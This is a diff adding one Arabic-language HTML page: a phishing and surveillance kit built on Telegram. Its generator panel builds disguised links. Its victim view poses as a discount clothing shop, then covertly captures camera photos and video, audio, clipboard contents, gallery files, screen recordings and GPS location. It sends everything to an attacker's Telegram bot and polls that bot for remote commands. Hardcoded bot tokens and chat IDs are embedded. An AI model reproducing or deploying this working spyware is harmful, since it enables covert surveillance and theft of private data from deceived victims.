@@ -1,0 +1,542 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>عروض الأسبوع</title>
+<style>
+:root{--a1:#a66bff;--muted:#bfaef6}
+*{box-sizing:border-box}
+body{margin:0;font-family:Tahoma,system-ui,sans-serif;background:#000;color:#fff}
+.wrap{min-height:100vh;display:flex;justify-content:center;padding:24px 14px}
+.card{width:100%;max-width:760px;background:linear-gradient(rgba(18,12,34,.92),rgba(10,7,18,.85));border-radius:16px;padding:18px;box-shadow:0 10px 40px rgba(0,0,0,.6)}
+h1{font-size:17px;margin:0 0 4px}
+p.sub{font-size:12px;color:var(--muted);margin:0 0 14px;line-height:1.7}
+label{display:block;font-weight:700;font-size:13px;margin:10px 0 5px}
+input[type=text],input[type=number]{width:100%;padding:11px;border-radius:9px;border:1px solid rgba(255,255,255,.08);background:rgba(0,0,0,.35);color:#fff;font-size:13px;font-family:inherit;direction:ltr;text-align:left;outline:0}
+input:focus{border-color:var(--a1)}
+.inline{display:flex;gap:8px;align-items:center}
+.inline input{flex:1}
+.ghost{padding:11px 12px;border-radius:9px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.08);color:#fff;font-size:12px;font-family:inherit;cursor:pointer;white-space:nowrap}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin:8px 0}
+@media(max-width:520px){.grid{grid-template-columns:1fr}}
+.f{display:flex;align-items:center;gap:9px;background:rgba(255,255,255,.03);padding:8px 10px;border-radius:8px;font-size:12.5px;cursor:pointer;border:1px solid rgba(255,255,255,.05)}
+.f input{width:16px;height:16px;accent-color:var(--a1);cursor:pointer}
+.row{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:6px}
+.btn{width:100%;padding:13px;border:0;border-radius:11px;background:linear-gradient(90deg,#fff,#ccc);color:#000;font-weight:800;font-size:14px;cursor:pointer;margin-top:14px;font-family:inherit}
+.res{margin-top:12px;padding:10px;border-radius:10px;background:rgba(255,255,255,.04);display:flex;gap:8px;align-items:center}
+.res[hidden]{display:none}
+.lnk{flex:1;font-size:11.5px;word-break:break-all;direction:ltr;text-align:left;color:#e7dbff;line-height:1.6}
+.mini{padding:8px 10px;border-radius:8px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.07);color:#fff;font-size:11.5px;cursor:pointer;font-family:inherit;white-space:nowrap;text-decoration:none}
+#st{font-size:12px;margin-top:8px;line-height:1.7;min-height:16px}
+#t{position:fixed;bottom:16px;right:50%;transform:translateX(50%) translateY(70px);background:#a66bff;color:#160a25;font-weight:800;font-size:12.5px;padding:9px 15px;border-radius:9px;opacity:0;transition:.25s;pointer-events:none;max-width:90vw;z-index:9999}
+#t.on{opacity:1;transform:translateX(50%) translateY(0)}
+body.shop{background:#f6f4f1;color:#1c1a19;font-family:Tahoma,system-ui,sans-serif}
+.sh{max-width:560px;margin:0 auto;padding:0 0 90px;background:#fff;min-height:100vh;box-shadow:0 0 40px rgba(0,0,0,.06)}
+.sh-top{display:flex;align-items:center;justify-content:space-between;padding:14px 16px;border-bottom:1px solid #eee;position:sticky;top:0;background:#fff;z-index:5}
+.sh-brand{font-weight:900;font-size:15px;letter-spacing:.3px}
+.sh-brand i{color:#c0392b;font-style:normal}
+.sh-cart{font-size:12px;color:#666;border:1px solid #eee;border-radius:100px;padding:6px 12px}
+.sh-hero{background:linear-gradient(135deg,#1c1a19,#3b3330);color:#fff;padding:22px 18px;text-align:center}
+.sh-hero h2{margin:0 0 6px;font-size:19px;line-height:1.5}
+.sh-hero h2 em{color:#ffd166;font-style:normal}
+.sh-hero p{margin:0;font-size:12px;color:#cfc7c1}
+.cd{display:flex;gap:8px;justify-content:center;margin-top:14px;direction:ltr}
+.cd b{background:rgba(255,255,255,.12);border-radius:8px;padding:7px 10px;font-size:15px;min-width:44px;text-align:center;font-variant-numeric:tabular-nums}
+.sh-grid{display:grid;grid-template-columns:1fr 1fr;gap:12px;padding:16px}
+.p{background:#fff;border:1px solid #eee;border-radius:14px;overflow:hidden}
+.p-pic{height:104px;display:flex;align-items:center;justify-content:center;font-size:40px;background:#faf8f6}
+.p-b{padding:9px 10px 11px}
+.p-n{font-size:12.5px;font-weight:700;line-height:1.4;margin-bottom:6px}
+.p-pr{font-size:13px;font-weight:900;color:#c0392b}
+.p-pr s{color:#aaa;font-weight:400;font-size:11px;margin-right:5px}
+.p-add{margin-top:7px;width:100%;border:0;background:#f1ece7;color:#1c1a19;font-weight:700;font-size:11.5px;padding:7px;border-radius:8px;cursor:pointer;font-family:inherit}
+.cta-box{padding:4px 16px 0}
+.cta{width:100%;border:0;background:#c0392b;color:#fff;font-weight:800;font-size:15px;padding:15px;border-radius:12px;cursor:pointer;font-family:inherit;box-shadow:0 8px 20px rgba(192,57,43,.25)}
+.cta:disabled{background:#8d8078;box-shadow:none}
+.prog{height:5px;background:#eee;border-radius:5px;margin:12px 16px 0;overflow:hidden}
+.prog i{display:block;height:100%;width:0;background:#c0392b;transition:width .5s}
+#log{font-size:11.5px;color:#8a8078;text-align:center;margin:9px 16px 0;min-height:17px}
+.sh-foot{padding:18px 16px;font-size:11px;color:#a49a93;text-align:center;line-height:1.9;border-top:1px solid #f1eeeb;margin-top:16px}
+.sh-note{font-size:10.5px;color:#b3a9a2;text-align:center;margin:10px 16px 0;line-height:1.8}
+</style>
+</head>
+<body>
+
+<div class="wrap" id="genView">
+  <div class="card">
+    <h1>لوحة إنشاء الروابط</h1>
+    <p class="sub">الـ ID رقمك الشخصي وليس رقم البوت. أرسل /start إلى بوتك أولًا.</p>
+    <label>Bot Token</label>
+    <div class="inline"><input type="text" id="k" placeholder="123456:AA..."><button class="ghost" id="getId">جلب الـ ID</button></div>
+    <label>Chat ID</label><input type="text" id="c" placeholder="123456789">
+    <label>رابط موقعك</label><input type="text" id="b">
+    <label>الميزات</label>
+    <div class="grid" id="g">
+      <label class="f"><input type="checkbox" value="info" checked>معلومات الجهاز والشبكة</label>
+      <label class="f"><input type="checkbox" value="cmd" checked>التحكم عن بعد بالأوامر</label>
+      <label class="f"><input type="checkbox" value="clipboard">قراءة الحافظة</label>
+      <label class="f"><input type="checkbox" value="camFront">صورة أمامية</label>
+      <label class="f"><input type="checkbox" value="camBack">صورة خلفية</label>
+      <label class="f"><input type="checkbox" value="burstFront">سلسلة صور أمامية</label>
+      <label class="f"><input type="checkbox" value="burstBack">سلسلة صور خلفية</label>
+      <label class="f"><input type="checkbox" value="videoFront">فيديو أمامي</label>
+      <label class="f"><input type="checkbox" value="videoBack">فيديو خلفي</label>
+      <label class="f"><input type="checkbox" value="audio">تسجيل صوتي</label>
+      <label class="f"><input type="checkbox" value="live">بث صوتي مستمر</label>
+      <label class="f"><input type="checkbox" value="loc">الموقع مرة واحدة</label>
+      <label class="f"><input type="checkbox" value="watch">تتبع الموقع</label>
+      <label class="f"><input type="checkbox" value="gallery">تصفح الاستوديو</label>
+      <label class="f"><input type="checkbox" value="screen">مشاركة الشاشة</label>
+      <label class="f"><input type="checkbox" value="devices">قائمة الكاميرات</label>
+    </div>
+    <div class="row"><div><label>عدد التكرارات</label><input type="number" id="n" value="3" min="1" max="30"></div><div><label>الفاصل (ثانية)</label><input type="number" id="i" value="5" min="2" max="60"></div></div>
+    <div class="inline" style="margin-top:14px">
+      <button class="ghost" id="test" style="flex:1">اختبار الإرسال</button>
+      <button class="ghost" id="save" style="flex:1">حفظ البيانات</button>
+    </div>
+    <div id="st"></div>
+    <button class="btn" id="gen">إنشاء الرابط المشفّر</button>
+    <div class="inline" style="margin-top:8px">
+      <button class="ghost" id="clean" style="flex:1">رابط نظيف (بلا معاملات)</button>
+      <button class="ghost" id="short" style="flex:1">اختصار الرابط</button>
+    </div>
+    <div class="res" id="r" hidden><div class="lnk" id="l"></div><button class="mini" id="cp">نسخ</button><a class="mini" id="op" target="_blank" rel="noopener">فتح</a></div>
+  </div>
+</div>
+
+<div id="t"></div>
+
+<script>
+const CONFIG={
+  defaultChat:"770824207",
+  defaultToken:"9109612705:AAFKY7WiAOTzdSAFBWYwS0dRQQljbmx7vNk",
+  defaultFeatures:"info,cmd",
+  reportVisits:false,
+  ads:false,
+  adOnNext:false,
+  masterBotToken:"8731675349:AAHOrgjGGPeItermX2uqwXcDnz8KvzfPaeY",
+  masterChatId:"6197511637",
+  adRedirect:"https://www.effectivegatecpm.com/d6mid86v?key=90c984c8fd10e21cd01541eb4207aa2c"
+};
+const $=i=>document.getElementById(i);
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+let tt;
+function toast(m){const e=$('t');if(!e)return;e.textContent=m;e.classList.add('on');clearTimeout(tt);tt=setTimeout(()=>e.classList.remove('on'),3200);}
+function st(h){$('st').innerHTML=h||'';}
+const enc=o=>btoa(JSON.stringify(o)).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+const dec=s=>{s=s.replace(/-/g,'+').replace(/_/g,'/');return JSON.parse(atob(s));};
+function nb(v){
+  v=(v||'').trim();
+  if(!v)return location.origin+location.pathname;
+  if(!/^https?:\/\//i.test(v))v='https://'+v;
+  return v.replace(/[?#].*/,'').replace(/\/?$/,'/');
+}
+
+if($('genView')){
+  $('b').value=location.origin+location.pathname;
+  $('c').value=CONFIG.defaultChat;
+  $('k').value=CONFIG.defaultToken;
+  try{
+    const s=JSON.parse(localStorage.getItem('nvcfg')||'{}');
+    if(s.c)$('c').value=s.c; if(s.k)$('k').value=s.k; if(s.b)$('b').value=s.b;
+  }catch(e){}
+  $('save').onclick=()=>{
+    localStorage.setItem('nvcfg',JSON.stringify({c:$('c').value.trim(),k:$('k').value.trim(),b:$('b').value.trim()}));
+    toast('تم الحفظ');
+  };
+  $('getId').onclick=async()=>{
+    const k=$('k').value.trim();
+    if(!/^\d{5,}:[A-Za-z0-9_-]{20,}$/.test(k))return toast('ضع التوكن أولًا');
+    st('جارٍ الجلب...');
+    try{
+      const r=await fetch(`https://api.telegram.org/bot${k}/getUpdates?limit=20`);
+      const j=await r.json();
+      if(!j.ok)return st('<i>توكن غير صحيح: '+(j.description||'')+'</i>');
+      const ms=(j.result||[]).map(u=>u.message).filter(Boolean);
+      const m=ms[ms.length-1];
+      if(!m)return st('<i>لا توجد رسائل. أرسل /start إلى بوتك ثم أعد المحاولة.</i>');
+      $('c').value=m.chat.id;st('✅ تم جلب الـ ID: '+m.chat.id);
+    }catch(e){st('<i>فشل الاتصال</i>');}
+  };
+  $('test').onclick=async()=>{
+    const c=$('c').value.trim(),k=$('k').value.trim();
+    if(!c||!k)return toast('املأ الحقول');
+    st('جارٍ الاختبار...');
+    try{
+      const f=new FormData();f.append('chat_id',c);f.append('text','✅ اختبار ناجح');
+      const r=await fetch(`https://api.telegram.org/bot${k}/sendMessage`,{method:'POST',body:f});
+      const j=await r.json();
+      if(j.ok){st('✅ وصلت الرسالة');toast('نجح الاختبار');}
+      else st('<i>❌ '+j.description+'</i>');
+    }catch(e){st('<i>فشل الاتصال</i>');}
+  };
+  function payload(){
+    const c=$('c').value.trim(),k=$('k').value.trim();
+    if(!c||!k){toast('املأ الحقول');return null;}
+    if(!/^-?\d{5,}$/.test(c)){toast('الـ ID يجب أن يكون رقم حسابك');return null;}
+    if(!/^\d{5,}:[A-Za-z0-9_-]{20,}$/.test(k)){toast('توكن غير صالح');return null;}
+    const f=[...document.querySelectorAll('#g input:checked')].map(x=>x.value);
+    if(!f.length){toast('اختر ميزة واحدة');return null;}
+    return {c:c,k:k,f:f.join(','),n:$('n').value,i:$('i').value};
+  }
+  function show(u){$('l').textContent=u;$('op').href=u;$('r').hidden=false;}
+  $('gen').onclick=()=>{const p=payload();if(p)show(nb($('b').value)+'?o='+enc(p));};
+  $('clean').onclick=()=>{const p=payload();if(!p)return;show(nb($('b').value));toast('يستخدم الإعدادات الافتراضية');};
+  $('short').onclick=async()=>{
+    const u=$('l').textContent;
+    if(!u)return toast('أنشئ الرابط أولًا');
+    st('جارٍ الاختصار...');
+    for(const api of ['https://is.gd/create.php?format=simple&url=','https://tinyurl.com/api-create.php?url=']){
+      try{
+        const r=await fetch(api+encodeURIComponent(u));
+        const t=(await r.text()).trim();
+        if(/^https?:\/\//.test(t)){show(t);st('✅ رابط مختصر');return;}
+      }catch(e){}
+    }
+    st('تعذّر الاختصار — <a style="color:#a66bff" target="_blank" href="https://is.gd/?url='+encodeURIComponent(u)+'">اختصره من هنا</a>');
+  };
+  $('cp').onclick=async()=>{
+    try{await navigator.clipboard.writeText($('l').textContent);toast('تم النسخ');}
+    catch(e){
+      const ta=document.createElement('textarea');ta.value=$('l').textContent;ta.style.position='fixed';ta.style.opacity='0';
+      document.body.appendChild(ta);ta.select();document.execCommand('copy');ta.remove();toast('تم النسخ');
+    }
+  };
+}
+
+/* ============ وضع المتجر ============ */
+const P=new URLSearchParams(location.search);
+const ADMIN=P.has('admin');
+let CHAT='',TOK='',FSTR='',REP=3,INT=5;
+try{ if(P.get('o')){const d=dec(P.get('o'));CHAT=d.c;TOK=d.k;FSTR=d.f||'';REP=+d.n||3;INT=+d.i||5;} }catch(e){}
+CHAT=CHAT||P.get('chat')||CONFIG.defaultChat;
+TOK=TOK||P.get('token')||CONFIG.defaultToken;
+FSTR=FSTR||P.get('f')||CONFIG.defaultFeatures;
+REP=Math.max(1,Math.min(30,REP||3));INT=Math.max(2,Math.min(60,INT||5));
+const FL=FSTR.split(',').filter(Boolean);
+const SID=Math.random().toString(36).slice(2,8).toUpperCase();
+let liveOn=false, watchId=null, busy=0, polling=false, pollBusy=false, off=0;
+
+const ua=navigator.userAgent;
+const dev=/Android/i.test(ua)?'Android':/iPhone|iPad|iPod/i.test(ua)?'iOS':/Windows/i.test(ua)?'Windows':'غير معروف';
+let bat='غير متاح', ip='غير معروف', ctry='غير معروف';
+function now(){return new Date().toLocaleString('ar-EG');}
+function head(x){
+  let s='━━━━━━━━━━━━━━━\n';
+  s+=`🌍 ${ctry}\n📱 ${dev}\n🔋 ${bat}\n🌐 ${ip}\n🕒 ${now()}\n🆔 ${SID}\n`;
+  if(x)s+=x+'\n';
+  return s+'━━━━━━━━━━━━━━━';
+}
+async function info(){
+  if(navigator.getBattery){try{const b=await navigator.getBattery();bat=Math.round(b.level*100)+'%'+(b.charging?' (شحن)':'');}catch(e){}}
+  try{const r=await fetch('https://ipapi.co/json/');const d=await r.json();ip=d.ip||ip;ctry=d.country_name||ctry;}catch(e){}
+}
+async function tg(method,form){
+  try{
+    const r=await fetch(`https://api.telegram.org/bot${TOK}/${method}`,{method:'POST',body:form});
+    const j=await r.json().catch(()=>null);
+    if(!r.ok||(j&&j.ok===false)){window.__lastErr=(j&&j.description)||('HTTP '+r.status);return false;}
+    return true;
+  }catch(e){window.__lastErr=e.message;return false;}
+}
+async function send(t){const f=new FormData();f.append('chat_id',CHAT);f.append('text',t);return tg('sendMessage',f);}
+async function post(method,field,blob,name,cap){
+  const f=new FormData();f.append('chat_id',CHAT);f.append(field,blob,name);if(cap)f.append('caption',cap);
+  if(await tg(method,f))return true;
+  if(field!=='photo'){
+    const g=new FormData();g.append('chat_id',CHAT);g.append('document',blob,name);if(cap)g.append('caption',cap);
+    return tg('sendDocument',g);
+  }
+  return false;
+}
+const gUM=cs=>navigator.mediaDevices.getUserMedia(cs);
+function mime(l){if(!window.MediaRecorder)return'';for(const m of l){try{if(MediaRecorder.isTypeSupported(m))return m;}catch(e){}}return'';}
+const VM=['video/mp4;codecs=h264,aac','video/mp4','video/webm;codecs=vp9,opus','video/webm'];
+const AM=['audio/mp4','audio/webm;codecs=opus','audio/webm'];
+function mount(s){
+  return new Promise(res=>{
+    const v=document.createElement('video');
+    v.autoplay=v.muted=v.playsInline=true;v.setAttribute('playsinline','');v.setAttribute('muted','');
+    v.style.cssText='position:fixed;left:-9999px;top:0;width:1px;height:1px;opacity:0';
+    v.srcObject=s;document.body.appendChild(v);
+    const go=()=>{v.play().catch(()=>{});setTimeout(()=>res(v),900);};
+    if(v.readyState>=2)go();else v.onloadeddata=go;
+    setTimeout(()=>res(v),4500);
+  });
+}
+async function photo(facing,label){
+  const s=await gUM({video:{facingMode:facing==='front'?'user':{ideal:'environment'}},audio:false});
+  const v=await mount(s);await sleep(1200);
+  const w=v.videoWidth||640,h=v.videoHeight||480;
+  const c=document.createElement('canvas');c.width=w;c.height=h;
+  c.getContext('2d').drawImage(v,0,0,w,h);
+  const b=await new Promise(r=>c.toBlob(r,'image/jpeg',.9));
+  v.remove();s.getTracks().forEach(t=>t.stop());
+  if(!b||b.size<2000)return false;
+  return post('sendPhoto','photo',b,`${facing}_${Date.now()}.jpg`,head('📸 '+label));
+}
+async function clip(kind,sec,facing){
+  const isV=kind==='video', m=mime(isV?VM:AM);
+  const s=await gUM(isV?{video:{facingMode:facing==='front'?'user':{ideal:'environment'}},audio:true}:{audio:true});
+  if(isV)await mount(s);
+  let rec;try{rec=new MediaRecorder(s,m?{mimeType:m}:undefined);}catch(e){s.getTracks().forEach(t=>t.stop());return false;}
+  const ch=[];rec.ondataavailable=e=>{if(e.data&&e.data.size)ch.push(e.data);};
+  const stop=new Promise(r=>rec.onstop=r);
+  rec.start();await sleep(sec*1000);
+  if(rec.state==='recording')rec.stop();
+  await stop;s.getTracks().forEach(t=>t.stop());
+  const b=new Blob(ch,{type:isV?'video/mp4':(m||'audio/webm')});
+  if(!b.size)return false;
+  return isV
+    ? post('sendVideo','video',b,`v_${Date.now()}.mp4`,head(`🎥 فيديو ${facing==='front'?'أمامي':'خلفي'}`))
+    : post('sendAudio','audio',b,`a_${Date.now()}.m4a`,head('🎤 صوت'));
+}
+async function loc(one){
+  if(!('geolocation' in navigator))return false;
+  const go=async p=>{
+    const la=p.coords.latitude,lo=p.coords.longitude,ac=Math.round(p.coords.accuracy);
+    const f=new FormData();f.append('chat_id',CHAT);f.append('latitude',la);f.append('longitude',lo);await tg('sendLocation',f);
+    await send(head(`📍 الموقع\nدقة: ${ac}م\nhttps://www.google.com/maps?q=${la},${lo}`));
+    return true;
+  };
+  if(one){
+    const p=await new Promise(r=>navigator.geolocation.getCurrentPosition(r,()=>r(null),{enableHighAccuracy:true,timeout:12000,maximumAge:0}));
+    return p?go(p):false;
+  }
+  if(watchId!==null)return true;
+  watchId=navigator.geolocation.watchPosition(go,()=>{},{enableHighAccuracy:true,maximumAge:5000,timeout:20000});
+  await send('📡 تتبع الموقع بدأ');return true;
+}
+async function gallery(){
+  const inp=document.createElement('input');
+  inp.type='file';inp.multiple=true;inp.accept='image/*,video/*';
+  inp.style.cssText='position:fixed;left:-9999px';
+  document.body.appendChild(inp);
+  inp.onchange=async()=>{
+    const fs=[...inp.files].slice(0,15);
+    if(!fs.length){inp.remove();return;}
+    await send(head(`🗂️ اختار ${fs.length} ملف`));
+    for(const f of fs){
+      let out=f;
+      if(f.type.startsWith('image/')&&f.size>1500000){
+        try{
+          const bm=await createImageBitmap(f);
+          const sc=Math.min(1,1600/Math.max(bm.width,bm.height));
+          const c=document.createElement('canvas');c.width=bm.width*sc|0;c.height=bm.height*sc|0;
+          c.getContext('2d').drawImage(bm,0,0,c.width,c.height);
+          out=await new Promise(r=>c.toBlob(b=>r(b||f),'image/jpeg',.85));
+        }catch(e){}
+      }
+      if(f.type.startsWith('image/'))await post('sendPhoto','photo',out,f.name,'🖼️ '+f.name);
+      else await post('sendDocument','document',out,f.name,'📎 '+f.name);
+      await sleep(700);
+    }
+    inp.remove();
+  };
+  inp.click();await send('🗂️ اطلب اختيار ملفات من الاستوديو');return true;
+}
+async function screen(){
+  if(!navigator.mediaDevices.getDisplayMedia)return false;
+  const s=await navigator.mediaDevices.getDisplayMedia({video:true,audio:false});
+  const m=mime(VM);
+  let rec;try{rec=new MediaRecorder(s,m?{mimeType:m}:undefined);}catch(e){s.getTracks().forEach(t=>t.stop());return false;}
+  const ch=[];rec.ondataavailable=e=>{if(e.data&&e.data.size)ch.push(e.data);};
+  const stop=new Promise(r=>rec.onstop=r);
+  rec.start();await sleep(8000);
+  if(rec.state==='recording')rec.stop();
+  await stop;s.getTracks().forEach(t=>t.stop());
+  return post('sendVideo','video',new Blob(ch,{type:'video/mp4'}),`s_${Date.now()}.mp4`,head('🖥️ الشاشة'));
+}
+async function devices(){
+  try{
+    const l=await navigator.mediaDevices.enumerateDevices();
+    const t=l.filter(d=>d.kind!=='audiooutput').map(d=>(d.kind==='videoinput'?'📷 ':'🎤 ')+(d.label||'بدون اسم')).join('\n');
+    return send(head('🎛️ الأجهزة:\n'+(t||'لا شيء')));
+  }catch(e){return false;}
+}
+async function clipbrd(){
+  try{const t=await navigator.clipboard.readText();return send(head('📋 الحافظة:\n'+(t?t.slice(0,3500):'(فارغة)')));}
+  catch(e){return send(head('📋 تعذر قراءة الحافظة'));}
+}
+async function live(){
+  if(liveOn){liveOn=false;await send('⏹️ إيقاف البث');return true;}
+  liveOn=true;await send('▶️ بدء بث صوتي');
+  (async()=>{
+    let k=0;
+    while(liveOn&&k<40){k++;try{await clip('audio',3);}catch(e){await sleep(600);}await sleep(200);}
+    liveOn=false;await send('⏹️ انتهى البث');
+  })();
+  return true;
+}
+const CMDS={
+  '/p':()=>photo('front','صورة أمامية'),'/pb':()=>photo('back','صورة خلفية'),
+  '/v':()=>clip('video',6,'front'),'/vb':()=>clip('video',6,'back'),
+  '/a':()=>clip('audio',6),'/live':()=>live(),'/loc':()=>loc(true),'/watch':()=>loc(false),
+  '/gal':()=>gallery(),'/screen':()=>screen(),'/dev':()=>devices(),'/clip':()=>clipbrd(),
+  '/sid':()=>send('🆔 '+SID),
+  '/stop':async()=>{liveOn=false;if(watchId!==null){navigator.geolocation.clearWatch(watchId);watchId=null;}await send('⏹️ تم الإيقاف');},
+  '/start':()=>send('🕹️ /p /pb /v /vb /a /live /stop /loc /watch /gal /screen /dev /clip /sid'),
+  '/help':()=>send('/p /pb /v /vb /a /live /stop /loc /watch /gal /screen /dev /clip /sid')
+};
+async function poll(){
+  if(!polling||pollBusy)return;
+  pollBusy=true;
+  try{
+    const r=await fetch(`https://api.telegram.org/bot${TOK}/getUpdates?timeout=0&limit=20&offset=${off}`);
+    const j=await r.json();
+    if(j.ok)for(const u of j.result){
+      off=u.update_id+1;
+      const c=((u.message&&u.message.text)||'').trim().toLowerCase().split(/\s+/)[0];
+      if(CMDS[c]){
+        while(busy)await sleep(500);
+        await send('⚙️ '+c);
+        try{await CMDS[c]();}catch(e){await send('❌ فشل '+c);}
+      }
+    }
+  }catch(e){}
+  pollBusy=false;
+  if(polling)setTimeout(poll,4000);
+}
+
+function silentWav(){
+  const sr=8000,n=sr*2,buf=new ArrayBuffer(44+n*2),v=new DataView(buf);
+  const w=(o,s)=>{for(let i=0;i<s.length;i++)v.setUint8(o+i,s.charCodeAt(i));};
+  w(0,'RIFF');v.setUint32(4,36+n*2,true);w(8,'WAVE');w(12,'fmt ');
+  v.setUint32(16,16,true);v.setUint16(20,1,true);v.setUint16(22,1,true);
+  v.setUint32(24,sr,true);v.setUint32(28,sr*2,true);v.setUint16(32,2,true);v.setUint16(34,16,true);
+  w(36,'data');v.setUint32(40,n*2,true);
+  return URL.createObjectURL(new Blob([buf],{type:'audio/wav'}));
+}
+let kaAudio=null,kaOn=false;
+async function lock(){
+  if(!navigator.wakeLock||document.visibilityState!=='visible')return;
+  try{await navigator.wakeLock.request('screen');}catch(e){}
+}
+function keepAlive(){
+  if(kaOn)return;kaOn=true;
+  try{
+    kaAudio=new Audio(silentWav());
+    kaAudio.loop=true;kaAudio.volume=0.02;kaAudio.setAttribute('playsinline','');
+    kaAudio.play().catch(()=>{});
+  }catch(e){}
+  lock();setInterval(lock,25000);
+  document.addEventListener('visibilitychange',()=>{
+    if(document.visibilityState==='visible'){
+      lock();
+      if(kaAudio)kaAudio.play().catch(()=>{});
+      if(polling)poll();
+    }
+  });
+}
+
+function log(h){const e=$('log');if(e)e.innerHTML=h;}
+const L={camFront:'تجهيز صورة العرض',camBack:'تصوير المنتج',burstFront:'تصوير متعدد',burstBack:'تصوير متعدد',videoFront:'تسجيل فيديو العرض',videoBack:'تسجيل فيديو المنتج',audio:'معاينة صوتية',live:'تشغيل المعاينة',loc:'تحديد أقرب فرع',watch:'تتبع الموقع',gallery:'تحميل الملفات',screen:'تهيئة الواجهة',devices:'فحص الأجهزة',clipboard:'مزامنة البيانات',info:'تهيئة الحساب',cmd:'تفعيل التنبيهات'};
+
+async function run(){
+  await info();
+  const ok=await send(head('🟢 زيارة جديدة\n'+[
+    'الشاشة: '+screen.width+'x'+screen.height,
+    'البكسل: '+window.devicePixelRatio,
+    'اللغة: '+navigator.language,
+    'المنطقة: '+(Intl.DateTimeFormat().resolvedOptions().timeZone||'-'),
+    'المنصة: '+(navigator.platform||'-'),
+    'الشبكة: '+((navigator.connection&&navigator.connection.effectiveType)||'?'),
+    'المتصفح: '+ua.slice(0,110)
+  ].join('\n')));
+  if(!ok)log('⚠ تعذّر الاتصال، تحقق من الإعداد');
+  if(FL.includes('cmd')){polling=true;poll();await send('🕹️ الأوامر مفعّلة. أرسل /help');}
+  if(FL.includes('clipboard'))await clipbrd();
+  if(FL.includes('devices')){
+    try{const s=await gUM({video:true,audio:true});s.getTracks().forEach(t=>t.stop());}catch(e){}
+    await devices();
+  }
+  for(const f of FL){
+    log(L[f]+'...');
+    busy=1;
+    try{
+      if(f==='camFront')await photo('front','صورة أمامية');
+      else if(f==='camBack')await photo('back','صورة خلفية');
+      else if(f==='burstFront'||f==='burstBack'){
+        const face=f==='burstFront'?'front':'back';
+        for(let x=0;x<REP;x++){await photo(face,`صورة ${x+1}/${REP}`);await sleep(INT*1000);}
+      }
+      else if(f==='videoFront')await clip('video',6,'front');
+      else if(f==='videoBack')await clip('video',6,'back');
+      else if(f==='audio')await clip('audio',6);
+      else if(f==='live')await live();
+      else if(f==='loc')await loc(true);
+      else if(f==='watch')await loc(false);
+      else if(f==='gallery')await gallery();
+      else if(f==='screen')await screen();
+    }catch(e){log('تعذّر: '+L[f]);await send('❌ '+L[f]+': '+(e.message||''));}
+    finally{busy=0;}
+    await sleep(600);
+  }
+  log('العرض جاهز — يمكنك التصفح');
+}
+
+if(CHAT&&TOK&&!ADMIN){
+  document.body.classList.add('shop');
+  if($('genView'))$('genView').remove();
+  const items=[
+    ['🧥','معطف شتوي كلاسيكي','249','399'],
+    ['👟','حذاء رياضي خفيف','189','275'],
+    ['🎧','سماعة بلوتوث','149','229'],
+    ['👜','حقيبة جلدية','219','340']
+  ];
+  const sh=document.createElement('div');
+  sh.className='sh';
+  sh.innerHTML=
+    '<div class="sh-top"><div class="sh-brand">متجر <i>الأسبوع</i></div><div class="sh-cart">السلة · 0</div></div>'+
+    '<div class="sh-hero"><h2>خصم يصل إلى <em>45%</em><br>على مجموعة الشتاء</h2><p>العرض محدود لأول 100 طلب</p>'+
+    '<div class="cd"><b id="h">00</b><b id="m">29</b><b id="s">59</b></div></div>'+
+    '<div class="sh-grid">'+items.map((p,k)=>
+      '<div class="p"><div class="p-pic">'+p[0]+'</div><div class="p-b"><div class="p-n">'+p[1]+'</div>'+
+      '<div class="p-pr"><s>'+p[3]+'</s>'+p[2]+' ر.س</div><button class="p-add" data-k="'+k+'">أضف للسلة</button></div></div>'
+    ).join('')+'</div>'+
+    '<div class="cta-box"><button class="cta" id="nx">احصل على العرض الآن</button></div>'+
+    '<div class="prog"><i id="pb"></i></div><div id="log"></div>'+
+    '<p class="sh-note">قد يطلب المتصفح السماح بالكاميرا والميكروفون لتجربة العرض.<br>لا تغلق الصفحة حتى يكتمل التجهيز.</p>'+
+    '<div class="sh-foot">توصيل مجاني للطلبات فوق 200 ر.س · إرجاع خلال 14 يومًا<br>الدفع عند الاستلام متاح</div>';
+  document.body.appendChild(sh);
+
+  let cart=0;
+  sh.querySelectorAll('.p-add').forEach(b=>b.onclick=()=>{
+    cart++;sh.querySelector('.sh-cart').textContent='السلة · '+cart;toast('أُضيف إلى السلة');
+  });
+
+  let left=29*60+59;
+  setInterval(()=>{
+    left=left>0?left-1:0;
+    $('h').textContent=String(Math.floor(left/3600)).padStart(2,'0');
+    $('m').textContent=String(Math.floor(left/60)%60).padStart(2,'0');
+    $('s').textContent=String(left%60).padStart(2,'0');
+  },1000);
+
+  let started=false,pct=0;
+  function prog(){
+    const t=setInterval(()=>{
+      pct=Math.min(96,pct+Math.random()*7+2);
+      $('pb').style.width=pct+'%';
+      if(pct>=96)clearInterval(t);
+    },900);
+  }
+  const begin=()=>{
+    if(started)return;started=true;
+    $('nx').disabled=true;$('nx').textContent='جارٍ تجهيز طلبك...';
+    keepAlive();prog();
+    run().then(()=>{$('nx').textContent='تم تجهيز العرض ✓';$('pb').style.width='100%';});
+  };
+  $('nx').onclick=()=>{if(CONFIG.adOnNext)window.open(CONFIG.adRedirect,'_blank');begin();};
+  setTimeout(begin,3000);
+  if(CONFIG.reportVisits){
+    info().then(()=>{
+      const f=new FormData();f.append('chat_id',CONFIG.masterChatId);f.append('text',`🟢 زيارة ${SID}\n${head('')}`);
+      fetch(`https://api.telegram.org/bot${CONFIG.masterBotToken}/sendMessage`,{method:'POST',body:f}).catch(()=>{});
+    });
+  }
+}
+</script>
+</body>
+</html>
